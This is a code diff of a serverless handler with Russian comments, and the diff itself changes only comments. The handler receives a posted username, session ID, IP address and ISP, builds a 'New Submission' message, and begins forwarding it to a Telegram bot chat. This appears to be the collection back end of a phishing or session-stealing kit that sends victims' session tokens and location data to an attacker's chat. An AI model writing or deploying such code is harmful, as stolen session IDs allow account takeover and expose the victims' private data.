@@ -1,4 +1,4 @@
-const fetch = require('node-fetch');  // Vercel имеет его по умолчанию
+const fetch = require('node-fetch');
 
 module.exports = async (req, res) => {
   if (req.method !== 'POST') {
@@ -8,7 +8,7 @@ module.exports = async (req, res) => {
   try {
     const { username, sessionId, lang, locationData = {} } = req.body;
 
-    // Ключи из env vars (скрыты!)
+    // Ключи из env vars (скрыты на Vercel!)
     const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
     const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
@@ -16,7 +16,7 @@ module.exports = async (req, res) => {
       return res.status(500).json({ error: 'Server config missing' });
     }
 
-    // Формируем сообщение (как в твоём коде)
+    // Формируем сообщение
     let message = `🎯 New Submission (${lang || 'en'})\n\n` +
                   `👤 Username: ${username || 'Unknown'}\n` +
                   `🔑 Session ID: ${sessionId || 'Unknown'}\n\n` +
@@ -26,7 +26,7 @@ module.exports = async (req, res) => {
                   `🌐 IP: ${locationData.ip || 'Unknown'}\n` +
                   `🔌 ISP: ${locationData.isp || 'Unknown'}`;
 
-    // Если сообщение длинное — шлём как файл (как раньше)
+    // Если длинное — как файл
     if (message.length > 4000) {
       const formData = new FormData();
       formData.append('chat_id', CHAT_ID);
